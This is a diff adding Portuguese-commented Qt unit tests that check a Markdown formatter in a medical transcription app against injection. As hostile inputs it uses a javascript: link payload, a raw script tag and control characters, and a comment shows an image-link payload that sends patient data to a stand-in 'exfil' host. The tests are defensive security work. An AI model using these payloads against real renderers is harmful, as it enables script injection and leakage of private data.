@@ -144,6 +144,72 @@ private slots:
     }
 
     // ═══════════════════════════════════════════════════════════════════════
+    // FormatadorMarkdown — SEGURANÇA / INJECTION (ID-240)
+    //
+    // OWASP A03:2021 Injection / CWE-79 (XSS) / CWE-116 (Improper Output
+    // Encoding). Markdown é formato feito para RENDERIZAÇÃO (preview no app,
+    // export PDF, GitHub, navegador). O formatador NÃO documenta que a saída
+    // é não-confiável — logo, conteúdo controlável pelo falante (nome via
+    // alias) e pelo texto transcrito deve ser neutralizado no output.
+    // Estes testes especificam o comportamento SEGURO desejado; falham
+    // (red TDD) enquanto formatador_markdown.cpp escrever os campos crus.
+    // ═══════════════════════════════════════════════════════════════════════
+
+    // Link Markdown com esquema perigoso no NOME do falante.
+    // [HACKER](javascript:alert(1)) renderiza um link clicável que executa JS;
+    // ![x](http://exfil/?d=PII) dispara requisição GET ao renderizar (exfil de PII).
+    void tdd_formatadorMarkdownNomeSemLink() {
+        FormatadorMarkdown fmt;
+        SegmentoTranscricao seg = makeSeg(0, "[HACKER](javascript:alert(1))",
+                                          "Paciente relata dor.");
+        QString saida = fmt.formatar({seg}, {}, "Consulta");
+
+        // Política: nenhum esquema executável deve sobreviver na saída renderizável.
+        QVERIFY2(!saida.contains("javascript:"),
+                 "Nome do falante produziu link javascript: ativo no Markdown "
+                 "(CWE-79). Escapar/neutralizar '[', ']', '(', ')' ou o esquema.");
+    }
+
+    // HTML embutido no TEXTO transcrito. Renderizadores Markdown comuns
+    // (CommonMark com raw-HTML, viewers Qt rich text) interpretam <script>.
+    void tdd_formatadorMarkdownTextoSemHtmlEmbutido() {
+        FormatadorMarkdown fmt;
+        SegmentoTranscricao seg = makeSeg(0, "MÉDICO",
+                                          "<script>x=1</script> diagnóstico");
+        QString saida = fmt.formatar({seg}, {}, "Consulta");
+
+        QVERIFY2(!saida.contains("<script>"),
+                 "Texto transcrito injetou tag <script> crua no Markdown "
+                 "(CWE-79). Escapar '<' para '&lt;' ou equivalente.");
+    }
+
+    // Caracteres de controle (NUL/SOH/US) no texto. Não devem quebrar a
+    // geração nem aparecer crus na saída (poluem terminal/parsers, podem
+    // truncar em C-strings ou mascarar conteúdo em viewers).
+    void tdd_formatadorMarkdownControleChars() {
+        FormatadorMarkdown fmt;
+        QString textoComControle = QStringLiteral("abc")
+                                       + QChar(u'\x00')   // NUL
+                                       + QStringLiteral("def")
+                                       + QChar(u'\x01')   // SOH
+                                       + QStringLiteral("ghi")
+                                       + QChar(u'\x1F');  // US (unit separator)
+        SegmentoTranscricao seg = makeSeg(0, "MÉDICO", textoComControle);
+
+        // 1) Não pode crashar / lançar ao formatar entrada hostil — se lançar,
+        //    o QtTest captura e marca o slot como falha (sem derrubar o processo).
+        QString saida = fmt.formatar({seg}, {}, "Consulta");
+
+        // 2) Não deve emitir os bytes de controle crus na saída.
+        QVERIFY2(!saida.contains(QChar(u'\x00')),
+                 "Saída contém NUL bruto (CWE-116)");
+        QVERIFY2(!saida.contains(QChar(u'\x01')),
+                 "Saída contém SOH bruto (CWE-116)");
+        QVERIFY2(!saida.contains(QChar(u'\x1F')),
+                 "Saída contém US bruto (CWE-116)");
+    }
+
+    // ═══════════════════════════════════════════════════════════════════════
     // FormatadorSRT
     // ═══════════════════════════════════════════════════════════════════════
 
